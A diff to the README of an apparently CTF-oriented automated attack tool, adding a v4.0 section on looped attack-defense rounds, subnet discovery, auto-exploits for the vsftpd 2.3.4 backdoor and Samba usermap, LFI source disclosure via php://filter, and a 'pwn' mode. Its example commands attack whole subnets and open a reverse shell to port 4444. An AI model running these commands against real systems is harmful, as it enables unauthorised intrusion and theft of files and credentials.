@@ -179,11 +179,35 @@ python3 run.py 10.0.0.5 --auto --loot --shell 10.8.1.5:4444 --submit "python3 su
   and the exact command to run it (RCE → shell, SQLi → sqlmap, creds → login…).
 - 🙂 **Friendlier** — ASCII banner, per-run timing, and a one-line TL;DR summary.
 
+## v4.0 (current) — attack-defense & auto-exploit
+
+- 🔁 **Loop mode** `--loop 60` — re-attack + re-submit flags every N seconds
+  (built for attack-defense rounds).
+- 🛰️ **Subnet discovery** `--discover 10.0.0.0/24` — find live hosts fast, then attack them.
+- 💣 **Auto CVE exploits** `--exploit` — vsftpd 2.3.4 backdoor (pure stdlib),
+  Samba usermap, **plus LFI→source-disclosure** via `php://filter`.
+- 🎯 **One-shot pwn** `--pwn YOUR_IP` = `--auto --loot --steps --exploit --shell YOUR_IP:4444 --report`.
+- 📦 **Offline knowledge base** `kb [dir]` — dumps every advisor guide + payload
+  cheatsheet + a bundled 194-word dir wordlist (gobuster falls back to it, no internet needed).
+- 📄 **HTML report** `--html run.html` — styled, shareable.
+- 🌐 **Wider web checks** — `.git`, `.env`, backups, `phpinfo`, `server-status`, and more.
+
+```bash
+# attack-defense: discover the subnet, pwn every host, resubmit each round
+python3 run.py --discover 10.0.0.0/24 --pwn 10.8.1.5 --submit "python3 submitter.py" --loop 60
+
+# one host, full send
+python3 run.py 10.10.10.5 --pwn 10.8.1.5 --html loot.html
+
+# bake the offline cheat-sheet before the match
+python3 run.py kb ./ctf-notes
+```
+
 ## Roadmap (v5)
 
 - Parse LDAP / RPC output into the credstore
-- Auto-run easy CVE exploits (vsftpd backdoor, Samba usermap)
 - Default-credential spraying for web logins
+- Live multi-host TUI dashboard
 
 ---
 
